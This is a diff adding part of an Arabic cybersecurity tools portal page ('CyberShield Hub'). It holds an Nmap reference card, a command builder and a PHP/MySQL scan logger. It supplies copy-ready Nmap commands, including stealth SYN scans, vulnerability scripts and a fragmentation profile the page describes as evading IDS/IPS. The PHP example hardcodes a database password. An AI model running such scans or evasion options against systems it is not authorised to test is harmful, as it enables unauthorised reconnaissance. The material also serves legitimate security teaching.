+              نسخ
+            </button>
+</div>
+</div>
+</article>
+<!-- TOOL 3: NMAP (NETWORK MAPPER) -->
+<article class="tool-card rounded-xl bg-surface-container p-space-lg flex flex-col gap-space-lg shadow-xl relative overflow-hidden transition-all duration-300" data-category="recon" data-tool="nmap">
+<div class="flex flex-col lg:flex-row lg:items-center justify-between gap-space-md">
+<div class="flex items-start gap-space-md">
+<div class="w-14 h-14 rounded-lg bg-surface-container-lowest flex items-center justify-center text-primary-container shadow-inner">
+<span class="material-symbols-outlined text-3xl">radar</span>
+</div>
+<div class="flex flex-col">
+<div class="flex items-center gap-space-sm flex-wrap">
+<h2 class="font-headline-md text-headline-md text-primary font-bold">Nmap (Network Mapper)</h2>
+<span class="px-space-sm py-0.5 rounded bg-primary-container/15 text-primary-container font-label-status text-label-status">Reconnaissance // Mapping</span>
+<span class="px-space-sm py-0.5 rounded bg-surface-container-highest text-on-surface-variant font-code-snippet text-code-snippet" dir="ltr">v7.94SVN</span>
+<span class="px-space-sm py-0.5 rounded bg-surface-container-highest text-on-surface-variant font-label-caps text-label-caps" dir="ltr">Multi-Platform Engine</span>
+</div>
+<p class="font-body-md text-body-md text-secondary mt-1">
+                الاستخدام الأساسي: مسح الشبكات، اكتشاف الأجهزة النشطة، التعرف على إصدارات البرمجيات الخادمة (Service Banner Grabbing)، والتدقيق في الثغرات عبر محرك NSE.
+              </p>
+</div>
+</div>
+<div class="flex items-center gap-space-xs">
+<span class="px-space-sm py-1 rounded bg-surface-container-low text-primary font-code-terminal text-code-terminal flex items-center gap-1" dir="ltr">
+              RAW SOCKET CAPABLE
+            </span>
+</div>
+</div>
+<!-- Commands Showcase -->
+<div class="grid grid-cols-1 md:grid-cols-3 gap-space-md">
+<div class="p-space-md rounded-lg bg-surface-container-lowest flex flex-col justify-between gap-space-sm">
+<div class="flex items-center justify-between">
+<span class="font-label-caps text-label-caps text-secondary">1. المسح الخفي للمنافذ الشائعة</span>
+<button class="text-outline hover:text-primary text-code-snippet font-code-snippet flex items-center gap-1" onclick="copyTextSnippet('nmap -sS -p 1-1024 192.168.1.1', this)" type="button">
+<span class="material-symbols-outlined text-sm">content_copy</span>
+<span class="btn-label">نسخ</span>
+</button>
+</div>
+<code class="font-code-terminal text-code-terminal text-primary bg-surface-container p-2 rounded" dir="ltr">
+              nmap -sS -p 1-1024 192.168.1.1
+            </code>
+<p class="font-body-sm text-body-sm text-on-surface-variant">
+              فحص SYN الأسرع والأكثر تخفياً، لا يكمل المصافحة الثلاثية (Three-Way Handshake) لتقليل تسجيل الأثر في سجلات النظام.
+            </p>
+</div>
+<div class="p-space-md rounded-lg bg-surface-container-lowest flex flex-col justify-between gap-space-sm">
+<div class="flex items-center justify-between">
+<span class="font-label-caps text-label-caps text-primary-container">2. التحديد الشامل للإصدار والنظام</span>
+<button class="text-outline hover:text-primary text-code-snippet font-code-snippet flex items-center gap-1" onclick="copyTextSnippet('nmap -sV -sC -O 192.168.1.1', this)" type="button">
+<span class="material-symbols-outlined text-sm">content_copy</span>
+<span class="btn-label">نسخ</span>
+</button>
+</div>
+<code class="font-code-terminal text-code-terminal text-primary bg-surface-container p-2 rounded" dir="ltr">
+              nmap -sV -sC -O 192.168.1.1
+            </code>
+<p class="font-body-sm text-body-sm text-on-surface-variant">
+              تفعيل سكريبتات الفحص الافتراضية، مع قراءة بصمة نظام التشغيل (OS Fingerprinting) وتحديد أرقام إصدار الخدمات بدقة.
+            </p>
+</div>
+<div class="p-space-md rounded-lg bg-surface-container-lowest flex flex-col justify-between gap-space-sm">
+<div class="flex items-center justify-between">
+<span class="font-label-caps text-label-caps text-error">3. محرك اكتشاف الثغرات (Vuln Engine)</span>
+<button class="text-outline hover:text-primary text-code-snippet font-code-snippet flex items-center gap-1" onclick="copyTextSnippet('nmap --script vuln 192.168.1.1', this)" type="button">
+<span class="material-symbols-outlined text-sm">content_copy</span>
+<span class="btn-label">نسخ</span>
+</button>
+</div>
+<code class="font-code-terminal text-code-terminal text-primary bg-surface-container p-2 rounded" dir="ltr">
+              nmap --script vuln 192.168.1.1
+            </code>
+<p class="font-body-sm text-body-sm text-on-surface-variant">
+              تشغيل مصفوفة سكريبتات Lua المدمجة لفحص الثغرات الحرجة المعروفة والتأكد من مدى قابلية الهدف للاستغلال السريع.
+            </p>
+</div>
+</div>
+<!-- Flags Detailed Breakdown Table -->
+<div class="flex flex-col gap-space-sm">
+<span class="font-label-caps text-label-caps text-outline">جدول تفكيك أعلام وسائط Nmap (Flags Matrix)</span>
+<div class="w-full overflow-x-auto rounded-lg bg-surface-container-lowest">
+<table class="w-full text-right border-collapse">
+<thead>
+<tr class="bg-surface-container-high text-on-surface-variant font-label-status text-label-status">
+<th class="p-space-sm">العَلَم البرمجي (Flag)</th>
+<th class="p-space-sm">المسمى والوظيفة التكتيكية</th>
+<th class="p-space-sm">التأثير على بيئة الهدف</th>
+<th class="p-space-sm">حالة مستوى الصخب الأمني (Noise Level)</th>
+</tr>
+</thead>
+<tbody class="divide-y divide-surface-container font-body-sm text-body-sm">
+<tr class="hover:bg-surface-container/50">
+<td class="p-space-sm font-code-terminal text-code-terminal text-primary-container" dir="ltr">-sS</td>
+<td class="p-space-sm text-on-surface font-semibold">TCP SYN Stealth Scan</td>
+<td class="p-space-sm text-on-surface-variant">يرسل حزم SYN فقط دون إرسال ACK الختامية؛ لا يفتح جلسة كاملة.</td>
+<td class="p-space-sm"><span class="px-space-xs py-0.5 rounded bg-secondary/15 text-secondary font-label-caps text-label-caps">منخفض (Stealthy)</span></td>
+</tr>
+<tr class="hover:bg-surface-container/50">
+<td class="p-space-sm font-code-terminal text-code-terminal text-primary-container" dir="ltr">-sV</td>
+<td class="p-space-sm text-on-surface font-semibold">Service Version Detection</td>
+<td class="p-space-sm text-on-surface-variant">يسائل المنافذ المفتوحة لتحديد أسماء وإصدارات التطبيقات المستجيبة بدقة.</td>
+<td class="p-space-sm"><span class="px-space-xs py-0.5 rounded bg-primary-container/15 text-primary-container font-label-caps text-label-caps">متوسط (Logged)</span></td>
+</tr>
+<tr class="hover:bg-surface-container/50">
+<td class="p-space-sm font-code-terminal text-code-terminal text-primary-container" dir="ltr">-sC</td>
+<td class="p-space-sm text-on-surface font-semibold">Default NSE Scripts</td>
+<td class="p-space-sm text-on-surface-variant">ينفذ مجموعة واسعة من النصوص البرمجية الافتراضية للتحقق والتدقيق الأولي.</td>
+<td class="p-space-sm"><span class="px-space-xs py-0.5 rounded bg-tertiary-fixed-dim/20 text-tertiary-fixed-dim font-label-caps text-label-caps">مرتفع (Intrusive)</span></td>
+</tr>
+<tr class="hover:bg-surface-container/50">
+<td class="p-space-sm font-code-terminal text-code-terminal text-primary-container" dir="ltr">-O</td>
+<td class="p-space-sm text-on-surface font-semibold">OS Fingerprint Detection</td>
+<td class="p-space-sm text-on-surface-variant">يقارن استجابات TCP/IP مع قاعدة بيانات Nmap للتعرف على كيرنل النظام.</td>
+<td class="p-space-sm"><span class="px-space-xs py-0.5 rounded bg-secondary/15 text-secondary font-label-caps text-label-caps">منخفض إلى متوسط</span></td>
+</tr>
+<tr class="hover:bg-surface-container/50">
+<td class="p-space-sm font-code-terminal text-code-terminal text-error" dir="ltr">--script vuln</td>
+<td class="p-space-sm text-on-surface font-semibold">Vulnerability Audit Matrix</td>
+<td class="p-space-sm text-on-surface-variant">فحص نشط لاكتشاف الثغرات المعروفة مثل Heartbleed، MS17-010، وRCEs.</td>
+<td class="p-space-sm"><span class="px-space-xs py-0.5 rounded bg-error/15 text-error font-label-caps text-label-caps">مرتفع جداً (Alarm Triggering)</span></td>
+</tr>
+</tbody>
+</table>
+</div>
+</div>
+</article>
+</div>
+<!-- INTERACTIVE COMMAND BUILDER & SIMULATOR -->
+<section class="rounded-xl bg-surface-container p-space-lg flex flex-col gap-space-lg shadow-2xl relative overflow-hidden">
+<div class="flex items-center justify-between border-b border-surface-container-high pb-space-sm">
+<div class="flex items-center gap-space-sm">
+<div class="w-10 h-10 rounded bg-primary-container text-on-primary-container flex items-center justify-center">
+<span class="material-symbols-outlined">manufacturing</span>
+</div>
+<div class="flex flex-col">
+<h3 class="font-headline-sm text-headline-sm text-primary font-bold">المحاكي التفاعلي ومولد الأوامر التنفيذية الفورية</h3>
+<span class="font-body-sm text-body-sm text-on-surface-variant">قم بضبط المعايير المستهدفة ليتم تشييد الأمر البرمجي وتجهيزه للتنفيذ</span>
+</div>
+</div>
+<span class="hidden sm:inline-block px-space-sm py-1 rounded bg-surface-container-lowest font-code-snippet text-code-snippet text-secondary">
+          REAL-TIME COMPILER
+        </span>
+</div>
+<div class="grid grid-cols-1 lg:grid-cols-12 gap-space-lg">
+<!-- Controls Panel -->
+<div class="lg:col-span-6 flex flex-col gap-space-md">
+<!-- Target IP / Subnet -->
+<div class="flex flex-col gap-space-xs">
+<label class="font-label-caps text-label-caps text-on-surface-variant flex items-center justify-between" for="builderTargetIp">
+<span>عنوان الهدف (Target IP / CIDR):</span>
+<span class="text-secondary font-code-snippet text-code-snippet" dir="ltr">IPv4 / FQDN</span>
+</label>
+<input class="bg-surface-container-lowest text-primary font-code-terminal text-code-terminal px-space-md py-2.5 rounded-lg focus:outline-none focus:ring-1 focus:ring-primary-container" dir="ltr" id="builderTargetIp" type="text" value="192.168.1.100"/>
+</div>
+<!-- Port Range Selector -->
+<div class="flex flex-col gap-space-xs">
+<label class="font-label-caps text-label-caps text-on-surface-variant flex items-center justify-between" for="builderPortRange">
+<span>نطاق المنافذ (Port Scope):</span>
+<span class="text-primary-container font-code-snippet text-code-snippet" dir="ltr" id="portDisplayBadge">Top 100 Common Ports</span>
+</label>
+<select class="bg-surface-container-lowest text-on-surface text-body-sm font-semibold px-space-md py-2.5 rounded-lg focus:outline-none focus:ring-1 focus:ring-primary-container cursor-pointer" id="builderPortRange">
+<option value="-F">سريع: أهم 100 منفذ شائع (-F)</option>
+<option value="-p 1-1024">المنافذ القياسية المحجوزة (-p 1-1024)</option>
+<option value="-p-">كافة المنافذ الشاملة 65,535 منفذ (-p-)</option>
+<option value="-p 80,443,8080,8443">خدمات الويب المحددة (80, 443, 8080, 8443)</option>
+<option value="-p 21,22,23,25,53,445,3389">المنافذ الحساسة للمشاريع (Critical Admin Ports)</option>
+</select>
+</div>
+<!-- Scan Intensity Profile -->
+<div class="flex flex-col gap-space-xs">
+<label class="font-label-caps text-label-caps text-on-surface-variant flex items-center justify-between" for="builderScanProfile">
+<span>ملف التهديد والتخفي (Profile Profile):</span>
+<span class="text-tertiary-fixed-dim font-code-snippet text-code-snippet">Speed / IDS Avoidance</span>
+</label>
+<select class="bg-surface-container-lowest text-on-surface text-body-sm font-semibold px-space-md py-2.5 rounded-lg focus:outline-none focus:ring-1 focus:ring-primary-container cursor-pointer" id="builderScanProfile">
+<option value="-sS -T4">مسح SYN متوازن وفعال (-sS -T4)</option>
+<option value="-sS -T2 -f --data-length 24">فحص التخفي لتجاوز أنظمة IDS/IPS (-T2 -f)</option>
+<option value="-sV -sC -O -T4">فحص الاستطلاع الشامل للإصدارات (-sV -sC -O)</option>
+<option value="-sU -sS -T3">مسح هجين لمنافذ UDP و TCP معاً (-sU -sS)</option>
+<option value="--script vuln --script-timeout 5m">فحص تدقيق الثغرات المؤتمت (--script vuln)</option>
+</select>
+</div>
+<!-- Output Toggles -->
+<div class="flex flex-wrap items-center gap-space-md pt-space-xs">
+<label class="flex items-center gap-2 cursor-pointer">
+<input checked="" class="w-4 h-4 rounded bg-surface-container-lowest accent-primary-container" id="builderTogglePn" type="checkbox"/>
+<span class="font-body-sm text-body-sm text-on-surface">تخطي اكتشاف الاتصال (<span class="font-code-snippet text-primary" dir="ltr">-Pn</span>)</span>
+</label>
+<label class="flex items-center gap-2 cursor-pointer">
+<input checked="" class="w-4 h-4 rounded bg-surface-container-lowest accent-primary-container" id="builderToggleVerbose" type="checkbox"/>
+<span class="font-body-sm text-body-sm text-on-surface">إخراج تفصيلي حي (<span class="font-code-snippet text-primary" dir="ltr">-v</span>)</span>
+</label>
+<label class="flex items-center gap-2 cursor-pointer">
+<input class="w-4 h-4 rounded bg-surface-container-lowest accent-primary-container" id="builderToggleXml" type="checkbox"/>
+<span class="font-body-sm text-body-sm text-on-surface">حفظ بملف XML للأرشفة (<span class="font-code-snippet text-primary" dir="ltr">-oX scan.xml</span>)</span>
+</label>
+</div>
+</div>
+<!-- Terminal Output Simulator Box -->
+<div class="lg:col-span-6 flex flex-col rounded-lg bg-surface-container-lowest shadow-2xl overflow-hidden justify-between">
+<div class="p-space-md flex flex-col gap-space-sm">
+<div class="flex items-center justify-between">
+<div class="flex items-center gap-space-xs">
+<span class="w-2.5 h-2.5 rounded-full bg-secondary"></span>
+<span class="font-label-caps text-label-caps text-outline uppercase">الأمر الجاهز للتنفيذ (Constructed CLI String)</span>
+</div>
+<span class="font-code-snippet text-code-snippet text-primary-container">Terminal Safe</span>
+</div>
+<!-- Constructed Code String -->
+<div class="p-space-md rounded bg-surface-container flex items-center justify-between gap-space-sm">
+<code class="font-code-terminal text-code-terminal text-secondary font-bold break-all select-all" dir="ltr" id="assembledCommandOutput">
+                nmap -sS -T4 -Pn -v -F 192.168.1.100
+              </code>
+</div>
+<!-- Execution Breakdown Matrix -->
+<div class="flex flex-col gap-1.5 pt-space-xs">
+<span class="font-label-caps text-label-caps text-outline">المعطيات المتوقعة:</span>
+<div class="grid grid-cols-2 gap-space-xs text-body-sm">
+<div class="p-2 rounded bg-surface-container flex flex-col">
+<span class="text-outline text-label-caps">معدل استهلاك الحزم:</span>
+<span class="font-semibold text-primary" id="simulatedPktRate">~1,250 Packets/sec</span>
+</div>
+<div class="p-2 rounded bg-surface-container flex flex-col">
+<span class="text-outline text-label-caps">الوقت التقديري للمسح:</span>
+<span class="font-semibold text-primary" id="simulatedTimeEst">12 - 25 ثانية</span>
+</div>
+</div>
+</div>
+</div>
+<!-- Bottom Action Strip -->
+<div class="p-space-md bg-surface-container-high flex items-center justify-between gap-space-sm">
+<span class="font-body-sm text-body-sm text-on-surface-variant">جاهز للنسخ في Bash / Zsh / PowerShell</span>
+<button class="px-space-md py-2 rounded bg-primary-container hover:bg-primary-fixed-dim text-on-primary-container font-headline-sm text-body-md font-bold transition-all shadow-[0_0_16px_rgba(0,245,255,0.3)] flex items-center gap-1.5" id="copyAssembledBtn" type="button">
+<span class="material-symbols-outlined text-sm">copy_all</span>
+<span>نسخ الأمر فوراً</span>
+</button>
+</div>
+</div>
+</div>
+</section>
+<!-- BACKEND INTEGRATION & TELEMETRY LOGGING (XAMPP / PHP ARCHITECTURE) -->
+<section class="rounded-xl bg-surface-container p-space-lg flex flex-col gap-space-lg shadow-xl relative overflow-hidden">
+<div class="flex flex-col lg:flex-row lg:items-center justify-between gap-space-md">
+<div class="flex items-start gap-space-md">
+<div class="w-12 h-12 rounded-lg bg-surface-container-lowest flex items-center justify-center text-primary-container">
+<span class="material-symbols-outlined text-2xl">database</span>
+</div>
+<div class="flex flex-col">
+<h3 class="font-headline-md text-headline-md text-primary font-bold">بنية توثيق الفحص والأصول (XAMPP / PHP &amp; MySQL Telemetry Logger)</h3>
+<p class="font-body-md text-body-md text-on-surface-variant">
+              نموذج برمجي معتمد لربط مخرجات أدوات الفحص وتخزين نتائج المسح الميداني تلقائياً في خوادم XAMPP الموجهة للأمن السيبراني.
+            </p>
+</div>
+</div>
+<div class="flex items-center gap-space-xs">
+<span class="px-space-sm py-1 rounded bg-surface-container-highest text-secondary font-code-snippet text-code-snippet" dir="ltr">
+            REST API / PDO READY
+          </span>
+</div>
+</div>
+<div class="grid grid-cols-1 lg:grid-cols-12 gap-space-lg items-start">
+<!-- PHP Logger Script (LTR) -->
+<div class="lg:col-span-7 flex flex-col rounded-lg bg-surface-container-lowest shadow-2xl overflow-hidden">
+<div class="flex items-center justify-between px-space-md py-space-sm bg-surface-container-high text-on-surface-variant">
+<div class="flex items-center gap-space-xs" dir="ltr">
+<span class="material-symbols-outlined text-sm text-primary-container">code</span>
+<span class="font-code-snippet text-code-snippet text-on-surface">api/log_scan_asset.php</span>
+</div>
+<button class="copy-btn flex items-center gap-1 font-code-snippet text-code-snippet text-primary-container hover:text-primary transition-colors px-2 py-0.5 rounded bg-surface-container-highest" onclick="copyBlockContent('phpBlockText', this)" type="button">
+<span class="material-symbols-outlined text-xs">content_copy</span>
+<span class="btn-label">نسخ الكود</span>
+</button>
+</div>
+<pre class="p-space-md text-on-surface font-code-terminal text-code-terminal leading-relaxed overflow-x-auto selection:bg-primary-container selection:text-on-primary-container" dir="ltr" id="phpBlockText"><span class="text-tertiary-fixed-dim">&lt;?php</span>
+<span class="text-outline">// CyberShield Asset Scanner Ingestion Endpoint</span>
+<span class="text-secondary">header</span>(<span class="text-primary-container">'Content-Type: application/json; charset=utf-8'</span>);
+
+<span class="text-primary">$dsn</span> = <span class="text-primary-container">'mysql:host=localhost;dbname=cybershield_soc;charset=utf8mb4'</span>;
+<span class="text-primary">$user</span> = <span class="text-primary-container">'soc_logger'</span>;
+<span class="text-primary">$pass</span> = <span class="text-primary-container">'G7#x9$K!secure_vault'</span>;
+
+<span class="text-secondary">try</span> {
+    <span class="text-primary">$pdo</span> = <span class="text-secondary">new</span> PDO(<span class="text-primary">$dsn</span>, <span class="text-primary">$user</span>, <span class="text-primary">$pass</span>, [
+        PDO::ATTR_ERRMODE =&gt; PDO::ERRMODE_EXCEPTION,
+        PDO::ATTR_DEFAULT_FETCH_MODE =&gt; PDO::FETCH_ASSOC
+    ]);
+
+    <span class="text-primary">$input</span> = json_decode(file_get_contents(<span class="text-primary-container">'php://input'</span>), <span class="text-secondary">true</span>);
+
+    <span class="text-primary">$sql</span> = <span class="text-primary-container">"INSERT INTO scan_audit_logs 
+            (target_ip, tool_executed, scan_flags, ports_discovered, analyst_badge, risk_level) 
+            VALUES (:ip, :tool, :flags, :ports, :badge, :risk)"</span>;
+
+    <span class="text-primary">$stmt</span> = <span class="text-primary">$pdo</span>-&gt;prepare(<span class="text-primary">$sql</span>);
+    <span class="text-primary">$stmt</span>-&gt;execute([
+        <span class="text-primary-container">':ip'</span>      =&gt; <span class="text-primary">$input</span>[<span class="text-primary-container">'target_ip'</span>] ?? <span class="text-primary-container">'0.0.0.0'</span>,
+        <span class="text-primary-container">':tool'</span>    =&gt; <span class="text-primary">$input</span>[<span class="text-primary-container">'tool_name'</span>] ?? <span class="text-primary-container">'nmap'</span>,
+        <span class="text-primary-container">':flags'</span>   =&gt; <span class="text-primary">$input</span>[<span class="text-primary-container">'executed_command'</span>] ?? <span class="text-primary-container">''</span>,
+        <span class="text-primary-container">':ports'</span>   =&gt; json_encode(<span class="text-primary">$input</span>[<span class="text-primary-container">'open_ports'</span>] ?? []),
+        <span class="text-primary-container">':badge'</span>   =&gt; <span class="text-primary-container">'CS-ANALYST-77'</span>,
+        <span class="text-primary-container">':risk'</span>    =&gt; <span class="text-primary">$input</span>[<span class="text-primary-container">'risk_assessment'</span>] ?? <span class="text-primary-container">'INFO'</span>
+    ]);
+
+    <span class="text-secondary">echo</span> json_encode([<span class="text-primary-container">'status'</span> =&gt; <span class="text-primary-container">'SUCCESS'</span>, <span class="text-primary-container">'audit_id'</span> =&gt; <span class="text-primary">$pdo</span>-&gt;lastInsertId()]);
+} <span class="text-secondary">catch</span> (PDOException <span class="text-primary">$e</span>) {
+    http_response_code(<span class="text-secondary">500</span>);
+    <span class="text-secondary">echo</span> json_encode([<span class="text-primary-container">'error'</span> =&gt; <span class="text-primary">$e</span>-&gt;getMessage()]);
+}</pre>
+</div>
+<!-- SQL Schema & Deployment Architecture (RTL) -->
+<div class="lg:col-span-5 flex flex-col gap-space-md">
+<div class="p-space-md rounded-lg bg-surface-container-low flex flex-col gap-space-sm">
+<span class="font-headline-sm text-headline-sm text-primary flex items-center gap-space-xs">
+<span class="material-symbols-outlined text-secondary">table_chart</span>
+              مخطط قاعدة بيانات MySQL المقترح (Schema)
+            </span>
+<p class="font-body-sm text-body-sm text-on-surface-variant leading-relaxed">
+              لتسجيل كافة العمليات في بيئة خادم XAMPP المحلية للرجوع إليها أثناء إعداد تقارير الـ Post-Incident أو تدقيق الامتثال الأمني:
+            </p>
+<div class="rounded bg-surface-container-lowest p-space-sm font-code-terminal text-code-snippet text-outline-variant overflow-x-auto" dir="ltr">
+<span class="text-secondary">CREATE TABLE</span> <span class="text-primary">scan_audit_logs</span> (<br/>
+                <span class="text-primary-container">id</span> INT AUTO_INCREMENT PRIMARY KEY,<br/>
+                <span class="text-primary-container">target_ip</span> VARCHAR(45) NOT NULL,<br/>
+                <span class="text-primary-container">tool_executed</span> VARCHAR(50) NOT NULL,<br/>
+                <span class="text-primary-container">scan_flags</span> TEXT,<br/>
+                <span class="text-primary-container">ports_discovered</span> JSON,<br/>
+                <span class="text-primary-container">analyst_badge</span> VARCHAR(30),<br/>
+                <span class="text-primary-container">risk_level</span> ENUM('INFO','LOW','MED','HIGH','CRITICAL'),<br/>
+                <span class="text-primary-container">timestamp</span> TIMESTAMP DEFAULT CURRENT_TIMESTAMP<br/>
+              ) ENGINE=InnoDB;
+            </div>
+<div class="flex items-center gap-space-xs pt-space-xs">
+<span class="w-2 h-2 rounded-full bg-secondary"></span>
+<span class="font-body-sm text-body-sm text-secondary">متوافق مع محرك MariaDB / MySQL 8.0 في XAMPP</span>
+</div>
+</div>
+<div class="p-space-md rounded-lg bg-surface-container-lowest flex items-center justify-between">
+<div class="flex flex-col">
+<span class="font-headline-sm text-headline-sm text-primary">تحميل حزمة التهيئة الجاهزة</span>
+<span class="font-body-sm text-body-sm text-on-surface-variant">تتضمن كود PHP، مخطط SQL، وسكريبت ربط Nmap بالـ Webhook</span>
+</div>
+<button class="px-space-md py-2 rounded bg-surface-container-highest hover:bg-surface-bright text-primary font-semibold text-body-sm transition-all flex items-center gap-1.5" onclick="simulateDownloadZip()" type="button">
+<span class="material-symbols-outlined text-sm">archive</span>
+<span>تحميل ZIP</span>
+</button>
+</div>
+</div>
+</div>
+</section>
+</div>
+<!-- Notification Toast Container for Real-time Feedback -->
+<div class="fixed bottom-6 left-6 z-50 transform translate-y-20 opacity-0 transition-all duration-300 pointer-events-none flex items-center gap-space-sm px-space-md py- space-sm rounded-lg bg-surface-container-highest text-primary shadow-2xl border-none" id="toastNotification">
+<span class="material-symbols-outlined text-secondary" id="toastIcon">check_circle</span>
+<span class="font-body-sm text-body-sm font-semibold" id="toastMessage">تم نسخ الأمر إلى الحافظة بنجاح</span>
+</div>
+<!-- Interactive Client-side Script -->
+<script>
+    // Copy Snippet Logic with Visual Glow Feedback
+    function copyTextSnippet(text, buttonElement) {
+      if (navigator.clipboard) {
+        navigator.clipboard.writeText(text).then(() => {
+          triggerButtonFeedback(buttonElement, 'تم النسخ!');
+          showToast('تم نسخ الأمر إلى الحافظة بنجاح');
+        }).catch(() => fallbackCopy(text, buttonElement));
+      } else {
+        fallbackCopy(text, buttonElement);
+      }
+    }
+
+    function copyBlockContent(elementId, buttonElement) {
+      const el = document.getElementById(elementId);
+      if (!el) return;
+      const textToCopy = el.innerText;
+      copyTextSnippet(textToCopy, buttonElement);
+    }
+
+    function fallbackCopy(text, buttonElement) {
+      const textArea = document.createElement("textarea");
+      textArea.value = text;
+      textArea.style.position = "fixed";
+      textArea.style.opacity = "0";
+      document.body.appendChild(textArea);
+      textArea.focus();
+      textArea.select();
+      try {
+        document.execCommand('copy');
+        triggerButtonFeedback(buttonElement, 'تم النسخ!');
+        showToast('تم نسخ الأمر إلى الحافظة');
+      } catch (err) {
+        showToast('تعذر النسخ تلقائياً');
+      }
+      document.body.removeChild(textArea);
+    }
+
+    function triggerButtonFeedback(btn, message) {
+      if (!btn) return;
+      const label = btn.querySelector('.btn-label') || btn;
+      const originalText = label.innerText;
+      label.innerText = message;
+      btn.classList.add('text-secondary');
+      setTimeout(() => {
+        label.innerText = originalText;
+        btn.classList.remove('text-secondary');
+      }, 1800);
+    }
+
+    function showToast(message) {
+      const toast = document.getElementById('toastNotification');
+      const toastMsg = document.getElementById('toastMessage');
+      if (!toast || !toastMsg) return;
+      toastMsg.innerText = message;
+      toast.classList.remove('translate-y-20', 'opacity-0');
+      toast.classList.add('translate-y-0', 'opacity-100');
+      setTimeout(() => {
+        toast.classList.remove('translate-y-0', 'opacity-100');
+        toast.classList.add('translate-y-20', 'opacity-0');
+      }, 2500);
+    }
+
+    // Dynamic Command Assembling Playground
+    function assembleNmapCommand() {
+      const targetIp = (document.getElementById('builderTargetIp')?.value || '192.168.1.100').trim();
+      const portScope = document.getElementById('builderPortRange')?.value || '-F';
+      const scanProfile = document.getElementById('builderScanProfile')?.value || '-sS -T4';
+      const noPing = document.getElementById('builderTogglePn')?.checked ? '-Pn' : '';
+      const verbose = document.getElementById('builderToggleVerbose')?.checked ? '-v' : '';
+      const xmlOutput = document.getElementById('builderToggleXml')?.checked ? '-oX scan_results.xml' : '';
+
+      const commandParts = ['nmap', scanProfile];
+      if (noPing) commandParts.push(noPing);
+      if (verbose) commandParts.push(verbose);
+      if (portScope) commandParts.push(portScope);
+      if (xmlOutput) commandParts.push(xmlOutput);
+      commandParts.push(targetIp);
+
+      const assembled = commandParts.filter(Boolean).join(' ');
+      const outputEl = document.getElementById('assembledCommandOutput');
+      if (outputEl) {
+        outputEl.innerText = assembled;
+      }
+
+      // Update Simulated Metrics
+      const pktRate = document.getElementById('simulatedPktRate');
+      const timeEst = document.getElementById('simulatedTimeEst');
+      if (portScope === '-p-') {
+        if (pktRate) pktRate.innerText = '~3,500 Packets/sec';
+        if (timeEst) timeEst.innerText = '4 - 12 دقيقة';
+      } else if (scanProfile.includes('--script vuln')) {
+        if (pktRate) pktRate.innerText = '~800 Packets/sec (Payload Heavy)';
+        if (timeEst) timeEst.innerText = '3 - 8 دقائق';
+      } else {
+        if (pktRate) pktRate.innerText = '~1,250 Packets/sec';
+        if (timeEst) timeEst.innerText = '12 - 30 ثانية';
+      }
+    }
+
+    // Event Listeners for Playground Inputs
+    ['builderTargetIp', 'builderPortRange', 'builderScanProfile', 'builderTogglePn', 'builderToggleVerbose', 'builderToggleXml'].forEach(id => {
+      const el = document.getElementById(id);
+      if (el) {
+        el.addEventListener('input', assembleNmapCommand);
+        el.addEventListener('change', assembleNmapCommand);
+      }
+    });
+
+    const copyAssembledBtn = document.getElementById('copyAssembledBtn');
+    if (copyAssembledBtn) {
+      copyAssembledBtn.addEventListener('click', function() {
+        const cmd = document.getElementById('assembledCommandOutput')?.innerText || '';
+        copyTextSnippet(cmd, this);
+      });
+    }
+
+    // Category Filter Chips
+    const filterPills = document.querySelectorAll('.category-pill');
+    const toolCards = document.querySelectorAll('.tool-card');
+
+    filterPills.forEach(pill => {
+      pill.addEventListener('click', function() {
+        filterPills.forEach(p => {
+          p.classList.remove('bg-primary-container', 'text-on-primary-container');
+          p.classList.add('bg-surface-container-highest', 'text-on-surface-variant');
+        });
+        this.classList.add('bg-primary-container', 'text-on-primary-container');
+        this.classList.remove('bg-surface-container-highest', 'text-on-surface-variant');
+
+        const filter = this.getAttribute('data-filter');
+        toolCards.forEach(card => {
+          if (filter === 'all' || card.getAttribute('data-category') === filter) {
+            card.classList.remove('hidden');
+          } else {
+            card.classList.add('hidden');
+          }
+        });
+      });
+    });
+
+    // Real-time Text Search Filtering
+    const searchInput = document.getElementById('toolSearchInput');
+    if (searchInput) {
+      searchInput.addEventListener('input', function(e) {
+        const query = e.target.value.toLowerCase().trim();
+        toolCards.forEach(card => {
+          const cardText = card.innerText.toLowerCase();
+          if (cardText.includes(query)) {
+            card.classList.remove('hidden');
+          } else {
+            card.classList.add('hidden');
+          }
+        });
+      });
+    }
+
+    // Telemetry View Selector
+    const viewSelector = document.getElementById('telemetryViewSelector');
+    if (viewSelector) {
+      viewSelector.addEventListener('change', function() {
+        const val = this.value;
+        toolCards.forEach(card => {
+          if (val === 'all') {
+            card.classList.remove('hidden');
+          } else if (val === 'offensive' && card.getAttribute('data-category') === 'exploit') {
+            card.classList.remove('hidden');
+          } else if (val === 'defensive' && card.getAttribute('data-category') === 'packet') {
+            card.classList.remove('hidden');
+          } else if (val === 'recon' && card.getAttribute('data-category') === 'recon') {
+            card.classList.remove('hidden');
+          } else {
+            card.classList.add('hidden');
+          }
+        });
+      });
+    }
+
+    // Simulated Action Handlers
+    document.getElementById('exportMdBtn')?.addEventListener('click', () => {
+      showToast('جاري تصدير وثيقة Markdown الشاملة للأوامر...');
+    });
+
+    document.getElementById('exportPdfBtn')?.addEventListener('click', () => {
+      showToast('جاري إنشاء تقرير الأدوات بصيغة PDF المعتمدة...');
+    });
+
+    function simulateDownloadZip() {
+      showToast('تم بدء تحميل حزمة ربط XAMPP و MySQL المصدرية');
+    }
+
+    // Initialize Simulator on Load
+    assembleNmapCommand();
+  </script>
+</div></main><footer class="w-full bg-surface-container-lowest text-on-surface-variant"><div class="w-full px-gutter py-space-xl"><div class="grid grid-cols-1 md:grid-cols-4 gap-space-xl mb-space-lg"><div class="flex flex-col gap-space-sm"><div class="flex items-center gap-space-sm"><span class="material-symbols-outlined text-primary-container">security</span><span class="font-headline-sm text-headline-sm text-primary font-bold">CyberShield Hub</span></div><p class="font-body-sm text-body-sm text-on-surface-variant leading-relaxed">بوابة الأمن السيبراني المتقدمة للمهندسين والمحللين الأمنيين في العالم العربي. تغطية شاملة للأدوات والتهديدات والهياكل الأمنية.</p></div><div class="flex flex-col gap-space-xs"><span class="font-label-status text-label-status text-on-surface uppercase mb-space-xs">المراجع والتوثيق الدولي</span><a class="font-body-sm text-body-sm text-on-surface-variant hover:text-primary transition-colors" href="#">إطار عمل MITRE ATT&amp;CK</a><a class="font-body-sm text-body-sm text-on-surface-variant hover:text-primary transition-colors" href="#">معايير أمان OWASP 